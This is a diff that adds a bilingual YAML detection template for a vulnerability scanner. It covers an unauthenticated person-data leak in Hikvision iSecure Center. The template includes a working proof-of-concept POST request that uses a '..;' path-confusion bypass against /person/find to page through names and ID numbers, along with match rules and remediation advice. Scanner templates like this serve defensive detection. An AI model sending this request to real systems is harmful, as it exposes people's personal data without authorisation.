@@ -1,0 +1,60 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-hik-isecure-personfind
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /isupm/api/api/..;/..;/person/find
+    Headers: "Content-Type: application/json;charset=utf-8"
+    PostData: "{\"organizationId\":\"root000000\",\"pageSize\":100,\"pageNo\":1,\"name\":\"\",\"casecadeSubOrganization\":1}"
+    AdditionalParams: ''
+    Remark: '借助 ..; 路径绕过鉴权调用人员检索接口，拉取全量人员信息'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      SUCCESS!
+      "code":"0"
+      personIndexCode
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '7.5'
+Fingerprint: 'Hikvision'
+Lang: [java]
+Tags: [info-leak]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 海康威视 iSecure Center 人员信息泄露（person/find 越权）
+    Description: |
+      海康威视综合安防管理平台 /isupm/api 接口可用 ..; 混淆路径绕过登录校验，未认证调用 /person/find 分页检索接口，返回人员姓名、证件、personIndexCode 等敏感信息。
+      判定依据：响应同时包含 SUCCESS!、"code":"0" 与 personIndexCode 字段（contains 多关键字），证明业务查询成功且返回人员数据。
+      已知边界：面向含 isupm 网关的 iSecure Center 部署；已修补鉴权或禁用该接口的版本不命中。
+    Solution: |
+      升级海康官方补丁；为 person/find 配置认证；网关侧拦截含 ..; 的请求路径。
+    AffectedProducts: 海康威视 iSecure Center 综合安防管理平台
+  en:
+    Name: Hikvision iSecure Center Person Info Leak (person/find bypass)
+    Description: |
+      The /isupm/api gateway of Hikvision iSecure Center can be bypassed with ..; obfuscated paths, letting unauthenticated callers page through /person/find and dump names, IDs and personIndexCode values.
+      Detection: response containing SUCCESS!, "code":"0" and personIndexCode together proves a successful business query with person data.
+      Limits: iSecure Center deployments exposing isupm; patched or disabled endpoints do not match.
+    Solution: |
+      Apply Hikvision patch; require auth for person/find; block ..; paths at the gateway.
+    AffectedProducts: Hikvision iSecure Center
